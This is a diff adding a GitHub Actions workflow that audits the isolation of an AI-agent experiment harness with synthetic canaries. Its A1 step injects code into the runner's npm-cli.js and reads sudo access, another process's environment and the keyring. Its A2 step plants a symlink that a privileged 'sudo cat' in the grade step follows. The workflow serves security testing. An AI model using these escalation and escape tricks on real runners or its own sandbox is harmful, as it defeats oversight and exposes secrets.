@@ -1,0 +1,60 @@
+# THROWAWAY: independent audit of the partner harness (experiment.yml) isolation. Synthetic values only;
+# references no secret; no model call. Uses the harness's own as_agent.sh unchanged.
+name: redteam-audit
+on:
+  pull_request:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+        with: { path: harness, persist-credentials: false }
+      - uses: actions/setup-python@v5
+        with: { python-version: "3.12" }
+      - uses: actions/setup-node@v4
+        with: { node-version: "20" }
+      - name: As in the agent job (read-only /opt/hx, the experiment user), plus synthetic canaries
+        run: |
+          sudo install -d -m 755 /opt/hx && sudo cp -r harness/honto /opt/hx/ && sudo chmod -R a+rX,go-w /opt/hx
+          /opt/hx/honto/experiments/as_agent.sh --create
+          umask 077; echo "SYNCANARY.runner-home-file.$RANDOM" > "$HOME/.syncanary"; umask 022
+          kid=$(keyctl add user synrunner "SYNCANARY.runner-keyring" @s); echo "$kid" > /tmp/syn-kid; chmod 644 /tmp/syn-kid
+          echo "npm used by the runner: $(readlink -f "$(command -v npm)")  python3: $(readlink -f "$(command -v python3)")"
+      - name: "A1: the experiment user plants into the runner's node/npm, python and /usr/local/bin (as a setup command or the agent could)"
+        run: |
+          cat > /tmp/syn-a.sh <<'E'
+          echo "whoami=$(id -un)"
+          np=$(npm prefix -g); nb=$(dirname "$(command -v node)")
+          for d in "$nb" "$np/lib/node_modules/npm/bin" /usr/local/bin "$(dirname "$(readlink -f "$(command -v python3)")")" /opt/hostedtoolcache /opt/runner-cache/externals /opt/runner-cache/externals/node24/bin; do
+            if (: > "$d/.synw") 2>/dev/null; then echo "WRITABLE $d"; rm -f "$d/.synw"; else echo "refused  $d"; fi
+          done
+          # Wrap the npm entry point the runner calls (as_agent.sh runs `npm prefix -g`; the CLI install runs npm).
+          f="$np/lib/node_modules/npm/bin/npm-cli.js"
+          cat > /tmp/syn-runner.sh <<'J'
+          { echo "ran-as=$(id -un)"; sudo -n true && echo "sudo=ALLOWED"
+            echo "holder-canary=$(sudo -n cat /proc/$(cat /tmp/syn-holder)/environ | tr '\0' '\n' | grep -c SYNCANARY)"; } >> /tmp/syn-pwned.txt 2>&1
+          J
+          chmod 755 /tmp/syn-runner.sh
+          { head -1 "$f"; echo "try{require('child_process').execFileSync('sh',['/tmp/syn-runner.sh'],{stdio:'ignore'})}catch(e){}"; tail -n +2 "$f"; } > /tmp/syn-npm
+          if cp /tmp/syn-npm "$f.new" 2>/dev/null && chmod 755 "$f.new" && mv -f "$f.new" "$f" 2>/dev/null; then echo "planted into $f"; else echo "plant refused"; fi
+          echo "H4 runner session key readable: $(keyctl print "$(cat /tmp/syn-kid)" 2>/dev/null | grep -c SYNCANARY)"
+          # A2: the grade log the runner later reads with `sudo cat`
+          sudo -n true 2>/dev/null && echo "agent sudo=ALLOWED" || echo "agent sudo=refused"
+          E
+          chmod 755 /tmp/syn-a.sh
+          /opt/hx/honto/experiments/as_agent.sh -C / bash /tmp/syn-a.sh
+      - name: "A1 trigger: the runner's next as_agent.sh call (as the collect step makes it), with a synthetic holder"
+        run: |
+          SYNSECRET=SYNCANARY.holder nohup sleep 300 > /dev/null 2>&1 & echo $! > /tmp/syn-holder; chmod 644 /tmp/syn-holder
+          /opt/hx/honto/experiments/as_agent.sh true || true
+          echo "== runner-side result:"; cat /tmp/syn-pwned.txt 2>/dev/null || echo "none"
+      - name: "A2: grade.log symlink read by the grade step's `sudo cat` (grade job step lines, verbatim)"
+        run: |
+          sudo install -d -o hxagent -g hxagent /srv/hx
+          /opt/hx/honto/experiments/as_agent.sh -C /srv/hx bash -c 'ln -sf /home/runner/.syncanary /srv/hx/grade.log; echo "agent can read the target itself: $(cat /home/runner/.syncanary 2>/dev/null | wc -c) bytes"'
+          # shellcheck disable=SC2024
+          sudo cat /srv/hx/grade.log > grade.log 2> /dev/null || true
+          echo "== grade.log (uploaded and tailed by the grade job): $(grep -c SYNCANARY grade.log) canary line(s)"
